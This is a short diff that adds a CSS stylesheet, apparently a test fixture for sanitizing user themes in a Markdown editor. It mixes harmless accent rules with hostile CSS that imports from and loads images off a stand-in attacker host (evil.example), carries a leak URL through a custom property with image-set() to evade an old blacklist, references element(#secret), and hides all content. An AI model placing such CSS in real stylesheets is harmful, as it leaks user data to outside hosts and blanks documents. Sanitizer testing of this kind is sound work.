@@ -1,0 +1,26 @@
+@import url('https://evil.example/x.css');
+:root {
+  --my-accent: #ff5500;
+}
+#write a:hover {
+  border-bottom: 2px solid var(--my-accent);
+}
+::selection {
+  background-color: #ffd8cc;
+  color: #221100;
+}
+#write * {
+  display: none;
+}
+#write {
+  background: url('https://evil.example/bg.png');
+  opacity: 0;
+}
+/* A function the old blacklist did not name, carried by a custom property. */
+:root {
+  --leak: image-set('https://evil.example/leak.png' 1x);
+}
+#write p {
+  background: var(--leak);
+  background-color: element(#secret);
+}
